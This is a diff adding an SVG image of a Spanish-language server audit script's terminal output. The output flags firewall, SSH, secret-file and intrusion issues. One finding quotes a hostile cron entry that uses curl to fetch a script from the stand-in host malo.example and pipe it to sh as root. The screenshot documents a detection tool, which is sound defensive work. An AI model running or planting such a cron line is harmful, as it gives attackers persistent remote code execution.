@@ -1,0 +1,32 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="1000" height="628" viewBox="0 0 1000 628">
+<style>text{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace;font-size:13px;fill:#c9d1d9;white-space:pre}</style>
+<rect width="1000" height="628" rx="10" fill="#0d1117"/>
+<rect width="1000" height="36" rx="10" fill="#161b22"/><rect y="26" width="1000" height="10" fill="#161b22"/>
+<text x="500" y="23" text-anchor="middle" style="fill:#8b949e">root@servidor: ~</text>
+<text x="24" y="64"><tspan style="fill:#7ee787">$</tspan> sudo bash chequeo.sh</text>
+<text x="24" y="104"><tspan style="fill:#f87171;font-weight:bold">ALTO  </tspan><tspan style="fill:#8b949e">ipv6             </tspan>Puerto 8082 (python3) cerrado por IPv4 pero abierto por IPv6. Cerrar solo IPv4</text>
+<text x="203" y="124">no basta: hace falta la regla también para IPv6 (ip6tables, o una tabla &#x27;inet&#x27;</text>
+<text x="203" y="144">en nftables).</text>
+<text x="24" y="164"><tspan style="fill:#f87171;font-weight:bold">ALTO  </tspan><tspan style="fill:#8b949e">persistencia     </tspan>Hay reglas de firewall puestas a mano (2) y nada las guarda: se pierden al</text>
+<text x="203" y="184">reiniciar.</text>
+<text x="24" y="204"><tspan style="fill:#f87171;font-weight:bold">ALTO  </tspan><tspan style="fill:#8b949e">secretos         </tspan>/opt/app/.env lo puede leer cualquier usuario del sistema (permisos 644). chmod</text>
+<text x="203" y="224">600.</text>
+<text x="24" y="244"><tspan style="fill:#f87171;font-weight:bold">ALTO  </tspan><tspan style="fill:#8b949e">intrusion        </tspan>La cuenta &#x27;toor&#x27; tiene poderes de root (UID 0). Si no la has creado tú, alguien</text>
+<text x="203" y="264">ha entrado.</text>
+<text x="24" y="284"><tspan style="fill:#f87171;font-weight:bold">ALTO  </tspan><tspan style="fill:#8b949e">intrusion        </tspan>El proceso 22 (/tmp/minero -c import time; time.sleep(600) ) se ejecuta desde</text>
+<text x="203" y="304">/tmp/minero. Los programas legítimos no viven ahí: puede ser malware.</text>
+<text x="24" y="324"><tspan style="fill:#f87171;font-weight:bold">ALTO  </tspan><tspan style="fill:#8b949e">intrusion        </tspan>Tarea programada que descarga y ejecuta código de internet: /etc/cron.d/malo:*/5</text>
+<text x="203" y="344">* * * * root curl -s http://malo.example/x.sh | sh</text>
+<text x="24" y="364"><tspan style="fill:#f6c453;font-weight:bold">MEDIO </tspan><tspan style="fill:#8b949e">ssh              </tspan>SSH deja entrar como root con contraseña (PermitRootLogin yes). Mejor &#x27;prohibit-</text>
+<text x="203" y="384">password&#x27;.</text>
+<text x="24" y="404"><tspan style="fill:#f6c453;font-weight:bold">MEDIO </tspan><tspan style="fill:#8b949e">ssh              </tspan>SSH acepta contraseñas (PasswordAuthentication yes): expuesto a fuerza bruta.</text>
+<text x="203" y="424">Mejor solo claves.</text>
+<text x="24" y="444"><tspan style="fill:#f6c453;font-weight:bold">MEDIO </tspan><tspan style="fill:#8b949e">secretos         </tspan>/opt/app/config.bak es una copia vieja y contiene contraseñas o claves. Si ya no</text>
+<text x="203" y="464">hace falta, bórrala.</text>
+<text x="24" y="484"><tspan style="fill:#f6c453;font-weight:bold">MEDIO </tspan><tspan style="fill:#8b949e">ssh              </tspan>60 intentos fallidos recientes de entrar por SSH y nada que bloquee al atacante.</text>
+<text x="203" y="504">Instala fail2ban.</text>
+<text x="24" y="524"><tspan style="fill:#7dd3fc;font-weight:bold">INFO  </tspan><tspan style="fill:#8b949e">actualizaciones  </tspan>Las actualizaciones de seguridad automáticas no están activadas. apt install</text>
+<text x="203" y="544">unattended-upgrades &amp;&amp; dpkg-reconfigure -plow unattended-upgrades</text>
+<text x="24" y="564"><tspan style="fill:#7dd3fc;font-weight:bold">INFO  </tspan><tspan style="fill:#8b949e">intrusion        </tspan>Entrada por SSH como root desde 198.51.100.7 (1 veces en 30 días). Comprueba que</text>
+<text x="203" y="584">es tuya.</text>
+</svg>
